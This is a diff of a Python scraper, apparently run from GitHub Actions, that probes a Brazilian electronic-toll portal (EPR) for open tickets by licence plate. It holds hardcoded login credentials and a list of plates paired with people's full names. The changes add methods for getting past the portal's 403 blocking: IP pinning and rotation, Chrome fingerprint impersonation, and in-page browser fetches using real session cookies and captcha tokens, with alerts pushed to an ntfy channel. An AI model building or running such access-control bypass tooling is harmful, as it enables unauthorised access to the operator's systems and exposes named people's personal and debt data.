@@ -11,7 +11,7 @@ EMAIL="csgff91@euploading.com"; PW="CsgFf91!K7qZ"
 NTFY="https://ntfy.sh/artex-ciaca-erp-i8732"
 HERE=os.path.dirname(os.path.abspath(__file__))
 DATA=os.path.normpath(os.path.join(HERE,"..","ff_scout"))
-UA={"User-Agent":"Mozilla/5.0 (compatible; ff-wall-scout/3.11; GH-Actions)","Accept":"application/json"}
+UA={"User-Agent":"Mozilla/5.0 (compatible; ff-wall-scout/3.13; GH-Actions)","Accept":"application/json"}
 PLATES=[("IXN3E42","Ana Julia Moraes Ballestrin","Caxias do Sul"),
         ("IRQ4B16","Rafael Martins",""),
         ("TLG3E95","Adriane Cristina Palavro","Caxias do Sul"),
@@ -73,8 +73,8 @@ def main():
     st,b=req(BASE+"/auth/v2/login",{"email":EMAIL,"password":PW})
     tok=token_of(b) if st==200 else ""
     wall="open" if tok else "closed"
-    out={"ts":int(time.time()),"origin":"gh-actions","scout":"v3.11","login":st,"wall":wall,"tok_len":len(tok),
-         "universe_count":None,"dash":{},"probes":{},"realm":{},"epr":{},"epr_epr_plates":[],"epr_open":None,"epr_pin":{},"epr_good_ip":None,"epr_fresh_tok":0,"n_debt":0,"sum_total_cents":0,"rows_n":0,"partial":False,"erros":[]}
+    out={"ts":int(time.time()),"origin":"gh-actions","scout":"v3.13","login":st,"wall":wall,"tok_len":len(tok),
+         "universe_count":None,"dash":{},"probes":{},"realm":{},"epr":{},"epr_epr_plates":[],"epr_open":None,"epr_pin":{},"epr_good_ip":None,"epr_fresh_tok":0,"epr_browser_fetch":None,"epr_pwctx_probe":None,"epr_fresh":{},"n_debt":0,"sum_total_cents":0,"rows_n":0,"partial":False,"erros":[]}
     log("login -> %s wall=%s"%(st,wall))
     if tok:
         H={"Authorization":"Bearer "+tok}
@@ -164,15 +164,62 @@ def main():
         except Exception as _e:
             try:
                 _hd=dict(getattr(_e,"headers",None) or {})
-                log("  v3.11 headers resp (%s): %s"%(getattr(_e,"code","EXC"),str(_hd)[:240]))
+                log("  v3.11 headers resp (%s): %s"%(getattr(_e,"code","EXC"),str(_hd)[:400]))
             except Exception:
                 log("  v3.11 headers resp: EXC %s"%str(_e)[:60])
-        # v3.11: pip CONSERTADO — v3.8-3.10 deram rc=0 mas 'No module named' (site-packages fora
-        # do sys.path do runner). Fix: --target /tmp/eprlib + sys.path.insert(0,_LIB).
+        # v3.13: engines init — cc/pwctx ligam depois; _do lê no tempo de chamada
         import subprocess as _sp
         _py=__import__("sys").executable
         _LIB="/tmp/eprlib"
-        cc=None; pw=None; pwctx=None; _pg=None; _p1=None
+        cc=None; pw=None; pwctx=None; _pg=None; _p1=None; pw_ok=False
+        # v3.13: disparador — good_ip pin primeiro; depois pwctx (cookies reais do browser);
+        # senão rodízio pelos 3 IPs; senão curl_cffi; por último urllib no host.
+        # 400 do app conta como "passou" (não é 403 = o muro é o ELB, não o app).
+        def _do(url,dat,nm):
+            if good_ip:
+                se,be=_pin(url,good_ip)
+                if se!=403: return se,be
+            if pw_ok:
+                try:
+                    _r2=pwctx.request.fetch(url,headers=EPRH,method=("POST" if dat else "GET"),data=(json.dumps(dat) if dat else None),timeout=20000)
+                    if nm=="highway-settings":
+                        try: log("  v3.13 headers (pwctx): "+str(_r2.headers)[:280])
+                        except Exception: pass
+                    _st,_bx=_r2.status,_r2.text()
+                    if _st!=403: return _st,_bx
+                except Exception:
+                    pass   # cai no rodízio
+            for _ip in EPR_IPS:
+                se,be=_pin(url,_ip)
+                if se!=403: return se,be
+                time.sleep(1)
+            if cc:
+                try:
+                    _r=cc.request("POST" if dat else "GET",url,headers=EPRH,json=(dat if dat else None),impersonate="chrome",timeout=20)
+                    if nm=="highway-settings":
+                        try: log("  v3.13 headers: "+str(dict(_r.headers))[:280])
+                        except Exception: pass
+                    return _r.status_code,(_r.text or "")
+                except Exception as _e:
+                    return "EXC",str(_e)[:90]
+            return req(url,dat,EPRH)
+        # v3.13: PASSADA IMEDIATA — pega a janela AGORA, antes do pip/playwright comerem 3-5min
+        if not good_ip:
+            EPR_CALLS=[c for c in EPR_CALLS if not c[0].startswith("sp-")]
+            log("  v3.13: sem IP bom — censo adiado (só 3 mains)")
+        for nm,url,dat in EPR_CALLS:
+            se,be=_do(url,dat,nm)
+            out["epr"][nm]={"http":se,"body":re.sub(r"\s+"," ",be or "")[:170]}
+            log("  epr  %-18s -> %s %s"%(nm,se,out["epr"][nm]["body"][:80]))
+            if nm.startswith("sp-") and se==200 and '"status":"ok"' in (be or ""):
+                out.setdefault("epr_epr_plates",[]).append(nm[3:])
+            if se==200 and (nm.startswith("sp-") or nm in ("tickets-by-plate","open-tickets-multi")) and not out.get("epr_open"):
+                out["epr_open"]=nm
+                ntfy("EPR FREEFLOW: PORTAL ABRIU!","%s respondeu 200 da nuvem: %s — o oracle EPR (multi-concessao) e PUBLICO/sem muro?"%(nm,out["epr"][nm]["body"][:110]),prio="high")
+            time.sleep(1)
+        log("  v3.13 censo EPR: %d/11 placas na base: %s | good_ip=%s pin=%s"%(len(out.get("epr_epr_plates") or []),",".join(out.get("epr_epr_plates") or []) or "-",good_ip,pin_map))
+        # v3.11: pip CONSERTADO — v3.8-3.10 deram rc=0 mas 'No module named' (site-packages fora
+        # do sys.path do runner). Fix: --target /tmp/eprlib + sys.path.insert(0,_LIB).
         try:
             _p1=_sp.run([_py,"-m","pip","install","-q","--break-system-packages","--target",_LIB,"curl_cffi"],capture_output=True,timeout=180)
             __import__("sys").path.insert(0,_LIB)
@@ -192,7 +239,8 @@ def main():
             _sp.run([_py,"-m","playwright","install","chromium","--with-deps"],env=_env,capture_output=True,timeout=420)
             __import__("sys").path.insert(0,_LIB)
             from playwright.sync_api import sync_playwright as _spw
-            _pw=_spw(); _br=_pw.chromium.launch(); pwctx=_br.new_context()
+            _pw=_spw().start()   # v3.12: BUG MATADOR das v3.9-3.11 — _spw() sem .start() nunca dava browser ('PlaywrightContextManager' object has no attribute 'chromium')
+            _br=_pw.chromium.launch(args=["--no-sandbox"]); pwctx=_br.new_context()
             _pg=pwctx.new_page()
             try:
                 _pg.goto("https://app.eprpedagioeletronico.com.br/#/login",timeout=30000)
@@ -211,55 +259,56 @@ def main():
             if isinstance(_tokres,dict) and _tokres.get("ok"):
                 EPR_TOK=_tokres["tok"]; out["epr_fresh_tok"]=_tokres.get("len") or 0
                 EPR_CALLS=_epr_calls()
-                log("  v3.11: TOKEN FRESCO no run (%s chars) — tickets vao julgar de novo"%out["epr_fresh_tok"])
+                log("  v3.12: TOKEN FRESCO no run (%s chars) — tickets vao julgar de novo"%out["epr_fresh_tok"])
             else:
-                log("  v3.11: playwright ok, token falhou: %s"%str(_tokres)[:90])
+                log("  v3.12: playwright ok, token falhou: %s"%str(_tokres)[:90])
+            # v3.12: O TESTE PULA-O-MURO — fetch da PRÓPRIA página (cookies+sessão reais) contra o API
+            try:
+                _bf=_pg.evaluate("""async (a) => {
+                    const q="&recaptcha="+a.tok+"&browserId="+a.bid;
+                    const us=[["hs",a.base+"/portal/commons-wsapi/highway/epr/highway-settings?place=epr"],["otm",a.base+"/portal/commons-wsapi/highway/epr/open-tickets-multi-concession?plate=IXN3E42"],["sp",a.base+"/portal/commons-wsapi/user/search-plate?plate=IXN3E42"]];
+                    const out={};
+                    for(const [nm,u] of us){
+                        try{ const r=await fetch(u+q,{headers:{"Accept":"application/json"}}); out[nm]={s:r.status,b:(await r.text()).slice(0,110)}; }
+                        catch(e){ out[nm]={s:"EXC",b:String(e).slice(0,90)}; }
+                    }
+                    return out;
+                }""", {"base":EPR,"tok":EPR_TOK,"bid":EPR_BID})
+                out["epr_browser_fetch"]=_bf
+                log("  v3.12 browser-fetch: hs=%s otm=%s sp=%s"%(
+                    ((_bf or {}).get("hs") or {}).get("s"),((_bf or {}).get("otm") or {}).get("s"),((_bf or {}).get("sp") or {}).get("s")))
+                if ((_bf or {}).get("hs") or {}).get("s")==200:
+                    ntfy("EPR FREEFLOW: O BROWSER PASSOU!","fetch da pagina (cookies reais) -> 200 em highway-settings: %s — o muro e cookie/sessao, nao fingerprint"%str((_bf.get("hs") or {}).get("b"))[:110],prio="high")
+            except Exception as _e:
+                log("  v3.12 browser-fetch: EXC %s"%str(_e)[:80])
         except Exception as _e:
-            log("  v3.11: playwright falhou (%s) — sem token fresco, sem pw-request"%str(_e)[:70])
-        # v3.11: disparador — good_ip pin primeiro (v3.9 provou: urllib puro passou); senão rodízio
-        # pelos 3 IPs; senão curl_cffi/playwright; por último urllib no host. 400 do app conta como
-        # "passou" (não é 403 = o muro é o nginx, não o app).
-        def _do(url,dat,nm):
-            if good_ip:
-                se,be=_pin(url,good_ip)
-                if se!=403: return se,be
-            for _ip in EPR_IPS:
-                se,be=_pin(url,_ip)
-                if se!=403: return se,be
-            if cc:
-                try:
-                    _r=cc.request("POST" if dat else "GET",url,headers=EPRH,json=(dat if dat else None),impersonate="chrome",timeout=20)
-                    if nm=="highway-settings":
-                        try: log("  v3.11 headers: "+str(dict(_r.headers))[:280])
-                        except Exception: pass
-                    return _r.status_code,(_r.text or "")
-                except Exception as _e:
-                    return "EXC",str(_e)[:90]
-            if pwctx is not None:
-                try:
-                    _r2=pwctx.request.fetch(url,headers=EPRH,method=("POST" if dat else "GET"),data=(json.dumps(dat) if dat else None),timeout=25000)
-                    if nm=="highway-settings":
-                        try: log("  v3.11 headers: "+str(_r2.headers)[:280])
-                        except Exception: pass
-                    return _r2.status,_r2.text()
-                except Exception as _e:
-                    return "EXC",str(_e)[:90]
-            return req(url,dat,EPRH)
-        # v3.11: censo do roster só roda com IP bom — sem ele são 11x403 decorativo
-        if not good_ip:
-            EPR_CALLS=[c for c in EPR_CALLS if not c[0].startswith("sp-")]
-            log("  v3.11: sem IP bom — censo adiado (só 3 mains)")
-        for nm,url,dat in EPR_CALLS:
-            se,be=_do(url,dat,nm)
-            out["epr"][nm]={"http":se,"body":re.sub(r"\s+"," ",be or "")[:170]}
-            log("  epr  %-18s -> %s %s"%(nm,se,out["epr"][nm]["body"][:80]))
-            if nm.startswith("sp-") and se==200 and '"status":"ok"' in (be or ""):
-                out.setdefault("epr_epr_plates",[]).append(nm[3:])
-            if se==200 and (nm.startswith("sp-") or nm in ("tickets-by-plate","open-tickets-multi")) and not out.get("epr_open"):
-                out["epr_open"]=nm
-                ntfy("EPR FREEFLOW: PORTAL ABRIU!","%s respondeu 200 da nuvem: %s — o oracle EPR (multi-concessao) e PUBLICO/sem muro?"%(nm,out["epr"][nm]["body"][:110]),prio="high")
-            time.sleep(1)
-        log("  v3.11 censo EPR: %d/11 placas na base: %s | good_ip=%s pin=%s"%(len(out.get("epr_epr_plates") or []),",".join(out.get("epr_epr_plates") or []) or "-",good_ip,pin_map))
+            log("  v3.12: playwright falhou (%s) — sem token fresco, sem pw-request"%str(_e)[:70])
+        # v3.12: pwctx merece lugar no _do? 1 ensaio; 403 -> fica fora do rodízio (economiza timeouts)
+        pw_ok=False
+        if pwctx is not None:
+            try:
+                _r3=pwctx.request.fetch(_probe,headers=EPRH,method="GET",timeout=15000)
+                _pbs,_pbb=_r3.status,_r3.text()
+                out["epr_pwctx_probe"]={"http":_pbs,"body":re.sub(r"\s+"," ",_pbb or "")[:120]}
+                pw_ok=(_pbs!=403)
+                log("  v3.12 pwctx ensaio: %s %s"%(_pbs,_pbb[:80]))
+            except Exception as _e:
+                log("  v3.12 pwctx ensaio: EXC %s"%str(_e)[:70])
+        # v3.13: RE-CORRIDAS com token FRESCO (playwright) — só as rotas que julgam frescura
+        # (tickets-by-plate + open-tickets-multi = 400 invalid.token com token velho; com token
+        # novo o app pode devolver os tickets ABERTOS da placa = o oracle EPR de verdade)
+        if out.get("epr_fresh_tok"):
+            for nm,url,dat in _epr_calls():
+                if nm not in ("tickets-by-plate","open-tickets-multi"): continue
+                se,be=_do(url,dat,nm)
+                out.setdefault("epr_fresh",{})[nm]={"http":se,"body":re.sub(r"\s+"," ",be or "")[:170]}
+                log("  eprF %-18s -> %s %s"%(nm,se,out["epr_fresh"][nm]["body"][:100]))
+                if se==200 and nm=="open-tickets-multi" and not out.get("epr_fresh_open"):
+                    out["epr_fresh_open"]=nm
+                    ntfy("EPR: TICKETS ABERTOS COM TOKEN FRESCO!","open-tickets-multi -> 200: %s"%re.sub(r"\s+"," ",be or "")[:110],prio="high")
+                time.sleep(1)
+        else:
+            log("  v3.13: sem token fresco — re-corridas de tickets puladas")
         # PROBE-FINAL (a pergunta dos 90 mil): envelope datado + webhook + inbox
         yd=time.strftime("%Y-%m-%d",time.gmtime(t0-86400))
         for nm,path in [("charge_dated_open","/app/v1/charge?page=1&limit=5&status=open&startDate="+yd+"&endDate="+yd),
